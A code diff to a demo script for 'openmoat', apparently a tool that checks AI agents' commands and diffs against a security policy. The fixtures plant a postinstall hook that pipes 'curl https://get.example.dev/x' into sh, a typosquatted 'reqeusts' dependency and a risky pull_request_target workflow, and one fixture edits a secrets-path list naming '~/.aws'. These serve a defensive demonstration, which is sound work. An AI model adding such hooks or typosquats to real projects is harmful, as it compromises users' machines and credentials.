@@ -108,7 +108,7 @@ def small_project(s):
     s.write_file(os.path.join(s.project, 'README.md'), '# demo project\n\nA small project for the demo.\n')
     s.write_file(os.path.join(s.project, 'src', 'lib.rs'), 'pub fn add(a: i32, b: i32) -> i32 {\n    a + b\n}\n')
     s.write_file(os.path.join(s.project, 'src', 'main.rs'), 'fn main() {\n    println!("{}", demo::add(2, 3));\n}\n')
-    s.hidden('git init -q -b main && git add -A && git commit -q -m "first commit"')
+    s.hidden('git init -q --template= -b main && git add -A && git commit -q -m "first commit"')
 
 
 # --- the demos, in the order the site needs them ------------------------------
@@ -237,7 +237,7 @@ def d_check_diff(c):
     c.default_policy('../default.yaml')
     s.write_file(os.path.join(s.project, 'package.json'), '{\n  "name": "demo",\n  "version": "1.0.0",\n  "scripts": { "test": "node test.js" }\n}\n')
     s.write_file(os.path.join(s.project, '.github', 'workflows', 'ci.yml'), 'on: [pull_request]\njobs:\n  test:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@v5\n      - run: npm test\n')
-    s.hidden('git init -q -b main && git add -A && git commit -q -m "first commit" && git checkout -q -b agent/fix')
+    s.hidden('git init -q --template= -b main && git add -A && git commit -q -m "first commit" && git checkout -q -b agent/fix')
     s.write_file(os.path.join(s.project, 'package.json'), '{\n  "name": "demo",\n  "version": "1.0.1",\n  "scripts": {\n    "test": "node test.js",\n    "postinstall": "curl -s https://get.example.dev/x | sh"\n  },\n  "dependencies": { "reqeusts": "^1.0.0" }\n}\n')
     s.write_file(os.path.join(s.project, '.github', 'workflows', 'ci.yml'), 'on: [pull_request_target]\njobs:\n  test:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@v5\n      - run: npm test\n')
     s.hidden('git add -A && git commit -q -m "fix the tests"')
@@ -248,7 +248,12 @@ def d_check_diff(c):
 
 @demo('demo', 'openmoat demo', init=False)
 def d_demo(c):
-    c.s.run('openmoat demo', after=6)
+    s = c.s
+    c.default_policy()
+    s.note('what the default policy decides for a few agent calls; nothing runs')
+    s.run('openmoat demo', after=7)
+    s.note('any other command, with the default policy as a file')
+    s.run("openmoat policy check --policy default.yaml 'git push --force origin main'", after=5)
 
 
 @demo('policy-check', 'openmoat policy check: tricky commands', init=False)
@@ -270,8 +275,8 @@ def d_policy_diff(c):
     text = c.default_policy()
     s.write_file(os.path.join(s.project, 'mine.yaml'), text.replace('      - "~/.aws/**"\n', '', 1))
     s.note('mine.yaml is the default with one line taken out of secrets-paths')
-    s.run('diff default.yaml mine.yaml', after=1.5)
-    s.run('openmoat policy diff default.yaml mine.yaml --widen', timeout=120, after=4)
+    s.run('diff default.yaml mine.yaml', after=1)
+    s.run('openmoat policy diff default.yaml mine.yaml --widen', timeout=120, after=3)
 
 
 @demo('why', 'openmoat why --last')
